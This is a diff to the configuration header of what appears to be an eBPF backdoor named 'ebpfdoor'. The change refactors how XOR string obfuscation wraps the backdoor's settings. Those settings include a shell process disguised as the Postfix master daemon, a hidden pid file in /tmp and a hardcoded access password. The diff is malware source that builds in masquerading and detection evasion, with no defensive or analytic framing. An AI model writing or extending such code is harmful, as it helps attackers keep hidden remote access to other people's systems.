@@ -4,14 +4,13 @@
 
 // ------------------[CONFIG]---------------------
 
-#define PROCESS_NAME MDK_PRNG_XOR_OBFA("ebpfdoor")
-// #define PID_PATH MDK_PRNG_XOR_OBFA("/tmp/.bpf.pid").c_str()
-#define FORK_PROCESS_NAME MDK_PRNG_XOR_OBFA("ebpfshell")
+#define PROCESS_NAME "ebpfdoor"
+#define FORK_PROCESS_NAME "ebpfshell"
 
 // -----------------------------------------------
 
 #ifndef PID_PATH
-#define PID_PATH MDK_PRNG_XOR_OBFA("/tmp/.door.pid").c_str()
+#define PID_PATH "/tmp/.door.pid"
 #endif
 
 #ifndef FILE_AM_TIME
@@ -19,13 +18,20 @@
 #endif
 
 #ifndef FORK_PROCESS_NAME
-#define FORK_PROCESS_NAME MDK_PRNG_XOR_OBFA("/usr/libexec/postfix/master")
+#define FORK_PROCESS_NAME "/usr/libexec/postfix/master"
 #endif
 
 #ifndef PASSWORD
-#define PASSWORD MDK_PRNG_XOR_OBFA("justforfun")
+#define PASSWORD "justforfun"
 #endif
 
 #ifndef MAX_CMD_LEN
 #define MAX_CMD_LEN 1024
 #endif
+
+// -----------------------------------------------
+
+#define CFG_PROCESS_NAME MDK_PRNG_XOR_OBFA(PROCESS_NAME)
+#define CFG_PID_PATH MDK_PRNG_XOR_OBFA(PID_PATH).c_str()
+#define CFG_FORK_PROCESS_NAME MDK_PRNG_XOR_OBFA(FORK_PROCESS_NAME)
+#define CFG_PASSWORD MDK_PRNG_XOR_OBFA(PASSWORD)
